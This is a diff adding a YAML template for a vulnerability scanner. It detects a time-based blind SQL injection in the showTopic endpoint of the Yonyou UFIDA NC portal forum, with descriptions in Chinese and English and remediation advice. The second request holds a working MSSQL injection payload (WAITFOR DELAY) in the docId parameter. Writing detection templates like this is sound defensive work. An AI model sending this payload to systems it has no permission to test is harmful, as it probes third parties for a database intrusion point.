@@ -1,0 +1,78 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3094
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /portal/fm/forum/main_action?cmd=showTopic&docId=11
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /portal/fm/forum/main_action?cmd=showTopic&docId=11');WAITFOR+DELAY+'0:0:5'+--+
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - sqli
+  - time-based
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友UFIDA NC showTopic存在SQL注入漏洞
+    Description: |-
+      用友UFIDA NC showTopic存在SQL注入漏洞，攻击者可通过该漏洞获取数据库敏感信息。
+      基线时间盲注：基线步将延时表达式替换为 0 实测耗时；注入步延时 5 秒；注入趟耗时 ≥ 基线 + 4000ms 即判定。只做延时探测不取数。 依据：公知利用特征：用友UFIDA NC portal 论坛 showTopic docId 参数 MSSQL 时间盲注（原文捕获包即含 11');WAITFOR 载荷，闭合结构保留、DELAY 归一为标准 '0:0:5' 形态）；第1步基线、第2步延迟5秒判定；原文请求带会话Cookie，若部署需登录则两步需同一会话
+      后端不支持该延时函数、接口需鉴权或网络抖动过大时漏报/偶发误判，命中后建议复核。
+    Solution: 使用参数化查询/预编译语句；对输入做类型与格式校验；数据库账号最小权限；升级官方修复版本。
+    AffectedProducts: app.name="用友 UFIDA NC" - 特征
+  en:
+    Name: Yonyou SQL Injection (Time-based Blind)
+    Description: |-
+      Baseline time-based blind: the baseline step replaces the delay expression with 0; the probe step delays 5 s; >= baseline + 4000 ms confirms it. Delay probing only.
+      Misses when the backend lacks the delay function or the endpoint requires authentication.
+    Solution: Use parameterized queries/prepared statements; validate input types; least-privilege DB accounts; upgrade to the official fixed version.
+    AffectedProducts: Yonyou
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/opyf21xy0n8u7bnl
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
